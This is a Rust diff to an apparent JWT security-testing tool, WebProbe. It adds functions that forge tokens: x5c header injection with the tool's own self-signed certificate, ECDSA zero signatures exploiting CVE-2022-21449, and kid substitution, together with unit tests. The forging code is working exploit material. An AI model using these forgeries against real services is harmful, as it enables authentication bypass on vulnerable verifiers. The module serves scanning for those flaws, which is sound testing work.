@@ -155,8 +155,36 @@ pub fn jwk_variant(t: &Jwt) -> Option<String> {
     {
         h.insert("kid".into(), JWK_KID.into());
     }
-    let hb = B64.encode(serde_json::to_vec(&h).ok()?);
-    let input = format!("{hb}.{}", t.payload_b64);
+    signed_with_test_key(&h, &t.payload_b64)
+}
+
+/// A self-signed certificate of WebProbe's test key (DER in Base64, as an
+/// "x5c" header holds it; RFC 7515, 4.1.6). Made once with OpenSSL: subject
+/// CN=webprobe-jwk-3f2c, valid from December 2026 for a hundred years.
+pub const X5C_CERT_B64: &str = "MIIDCTCCAfGgAwIBAgICPywwDQYJKoZIhvcNAQELBQAwHDEaMBgGA1UEAwwRd2VicHJvYmUtandrLTNmMmMwIBcNMjYxMjI1MDYzNzM5WhgPMjEyNjEyMDEwNjM3MzlaMBwxGjAYBgNVBAMMEXdlYnByb2JlLWp3ay0zZjJjMIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEAyd89wvkrSRWpxKfx+PukXCG45HA2ov+tjxdw4k+ma7yau3FxAEIEc1Dj0+yzuoaiBRpqpIin/qGSQayXUpKIJe4CM+cKkxDPH+WwL7F+MMAQejCKrtfnAp2gKZmrH9dOdnbE9Tg19ibkG7BDrN0hmYmw7Tzq2yBq45iVWXMjUFhT9qEmsiwzAhttVL+IlFu7ur2kcdChv5q8qw2FOq8tJJmeotAphCtCJV6TKHz/SIJPoE/YS1tLn8MQeO1XTRnarUw4JOa6MrmlSyzDVww6dB1HQXVfTnlCTZrOOBIoMD0T0hlaWuckIE719mEOxG8sWFjMmyORPttKk7ngvuYBsQIDAQABo1MwUTAdBgNVHQ4EFgQUiNx5G6LLPU3C4XZzV7rr4X9AxNcwHwYDVR0jBBgwFoAUiNx5G6LLPU3C4XZzV7rr4X9AxNcwDwYDVR0TAQH/BAUwAwEB/zANBgkqhkiG9w0BAQsFAAOCAQEAkSAhm9JR4gbm8pLT+e/VAclOfJPbcs2PHG/LTX3EJ9tEsjlk6+fbeTHNYFizfdEGxvFOM4SYCiqJTXDOQl1qJ6VPSoQEtBtGH7wEYVugOO+ZBSQc3Z5SJMYwtyofOILnt9GXDJ3HckQYFENJee7vttDih5W9I/zrcFu8Z+GXUKa5kkQUTKfnmCmt6gMcBgJmLYsaZ2gZhwK8OAKzc1SHpzt/TydbAPpVyYjU9+SW1ql8K8aDmhNyccW+ye08MkZzcbZbnxzp9h96HxjLDEN1NUg9al1na45/MgRuJXfo+SDNeEFzUJnhnRCyw24lpDGxnGnTu2TW1ngJhwDg6m5gZQ==";
+
+/// The token under alg RS256 with WebProbe's own certificate as its "x5c"
+/// chain, signed with that certificate's key. A verifier that takes the
+/// key from the chain without checking who issued it accepts the token.
+pub fn x5c_variant(t: &Jwt) -> Option<String> {
+    let mut h = t.header.clone();
+    h.insert("alg".into(), "RS256".into());
+    h.insert("x5c".into(), serde_json::json!([X5C_CERT_B64]));
+    // A thumbprint or an address of the real certificate would point the
+    // verifier away from the chain.
+    for other in ["x5t", "x5t#S256", "x5u", "jwk", "jku"] {
+        h.remove(other);
+    }
+    signed_with_test_key(&h, &t.payload_b64)
+}
+
+/// `header.payload` signed RS256 with WebProbe's test key.
+fn signed_with_test_key(
+    h: &serde_json::Map<String, serde_json::Value>,
+    payload_b64: &str,
+) -> Option<String> {
+    let hb = B64.encode(serde_json::to_vec(h).ok()?);
+    let input = format!("{hb}.{payload_b64}");
     let der = base64::engine::general_purpose::STANDARD
         .decode(JWK_KEY_DER_B64)
         .ok()?;
@@ -172,11 +200,53 @@ pub fn jwk_variant(t: &Jwt) -> Option<String> {
     Some(format!("{input}.{}", B64.encode(sig)))
 }
 
+/// The length in bytes of an ECDSA signature in a token: R and S side by
+/// side, each as long as the curve's order (RFC 7518, 3.4).
+fn ecdsa_signature_len(alg: &str) -> Option<usize> {
+    match alg {
+        "ES256" => Some(64),
+        "ES384" => Some(96),
+        "ES512" => Some(132),
+        _ => None,
+    }
+}
+
+/// An ECDSA token with R = S = 0 as its signature. A verifier that does
+/// not refuse zero takes it for any message and any key (CVE-2022-21449,
+/// Java 15 to 18). None when the token is not signed with ECDSA.
+pub fn zero_signature(t: &Jwt) -> Option<String> {
+    let len = ecdsa_signature_len(&t.alg())?;
+    Some(format!(
+        "{}.{}.{}",
+        t.header_b64,
+        t.payload_b64,
+        B64.encode(vec![0u8; len])
+    ))
+}
+
+/// The same token with a signature that is wrong but not zero (every
+/// byte 1, so R and S are in range on each curve): what tells a verifier
+/// that accepts only zeros from one that accepts anything.
+pub fn wrong_ecdsa_signature(t: &Jwt) -> Option<String> {
+    let len = ecdsa_signature_len(&t.alg())?;
+    Some(format!(
+        "{}.{}.{}",
+        t.header_b64,
+        t.payload_b64,
+        B64.encode(vec![1u8; len])
+    ))
+}
+
 /// The header `name` ("jku" / "x5u") set to `url`; payload and signature kept.
 pub fn header_url_variant(t: &Jwt, name: &str, url: &str) -> String {
     let mut h = t.header.clone();
     h.insert(name.into(), url.into());
     t.with_header(&h, &t.payload_b64, &t.signature_b64)
+}
+
+/// The token with another "kid"; payload and signature kept.
+pub fn with_kid(t: &Jwt, kid: &str) -> String {
+    header_url_variant(t, "kid", kid)
 }
 
 /// Zu4y's control token: the payload JSON replaced by "{", spaces, "}" of
@@ -552,6 +622,73 @@ mod forge_tests {
         // a BIT STRING after the algorithm identifier.
         assert!(spki.ends_with(&public), "SPKI does not wrap the PKCS#1 key");
         assert!(spki_pem(&spki).starts_with("-----BEGIN PUBLIC KEY-----\nMIIBIjAN"));
+    }
+
+    /// A token whose header says `alg`, with a signature of the right
+    /// length for it.
+    fn token_of(alg: &str, signature_len: usize) -> Jwt {
+        Jwt::parse(&format!(
+            "{}.{}.{}",
+            B64.encode(format!("{{\"alg\":\"{alg}\",\"x5t\":\"abc\"}}")),
+            B64.encode(r#"{"sub":"alice"}"#),
+            B64.encode(vec![7u8; signature_len])
+        ))
+        .unwrap()
+    }
+
+    #[test]
+    fn the_zero_signature_is_r_and_s_of_the_curves_length() {
+        // RFC 7518, 3.4: 64 octets for P-256, 96 for P-384, 132 for P-521.
+        for (alg, len) in [("ES256", 64), ("ES384", 96), ("ES512", 132)] {
+            let t = token_of(alg, len);
+            let zero = zero_signature(&t).unwrap();
+            let parts: Vec<&str> = zero.split('.').collect();
+            assert_eq!((parts[0], parts[1]), (&*t.header_b64, &*t.payload_b64));
+            assert_eq!(b64d(parts[2]).unwrap(), vec![0u8; len], "{alg}");
+            let wrong = wrong_ecdsa_signature(&t).unwrap();
+            let sig = b64d(wrong.rsplit('.').next().unwrap()).unwrap();
+            assert_eq!(sig.len(), len, "{alg}");
+            assert!(sig[..len / 2].iter().any(|&b| b != 0));
+            assert!(sig[len / 2..].iter().any(|&b| b != 0));
+        }
+        for alg in ["HS256", "RS256", "PS256", "EdDSA", "none"] {
+            assert_eq!(zero_signature(&token_of(alg, 32)), None, "{alg}");
+            assert_eq!(wrong_ecdsa_signature(&token_of(alg, 32)), None, "{alg}");
+        }
+    }
+
+    #[test]
+    fn the_x5c_token_verifies_under_the_certificate_it_carries() {
+        let forged = x5c_variant(&token_of("ES256", 64)).unwrap();
+        let t = Jwt::parse(&forged).unwrap();
+        assert_eq!(t.alg(), "RS256");
+        assert!(!t.header.contains_key("x5t"), "the old thumbprint is gone");
+        // RFC 7515, 4.1.6: an array of certificates in standard Base64.
+        let chain = t.header["x5c"].as_array().unwrap();
+        assert_eq!(chain.len(), 1);
+        let der = base64::engine::general_purpose::STANDARD
+            .decode(chain[0].as_str().unwrap())
+            .unwrap();
+        let (rest, cert) = x509_parser::parse_x509_certificate(&der).unwrap();
+        assert!(rest.is_empty());
+        // Self-signed, by the key the test key is the private half of.
+        cert.verify_signature(None).unwrap();
+        assert_eq!(cert.subject().to_string(), format!("CN={JWK_KID}"));
+        assert!(cert.validity().is_valid());
+        let public = cert.public_key().subject_public_key.data.to_vec();
+        let private = base64::engine::general_purpose::STANDARD
+            .decode(JWK_KEY_DER_B64)
+            .unwrap();
+        let key = ring::signature::RsaKeyPair::from_der(&private).unwrap();
+        assert_eq!(public, key.public().as_ref());
+        // The token's signature is good under the certificate's key.
+        let (input, sig) = forged.rsplit_once('.').unwrap();
+        ring::signature::UnparsedPublicKey::new(
+            &ring::signature::RSA_PKCS1_2048_8192_SHA256,
+            &public,
+        )
+        .verify(input.as_bytes(), &b64d(sig).unwrap())
+        .unwrap();
     }
 
     #[test]
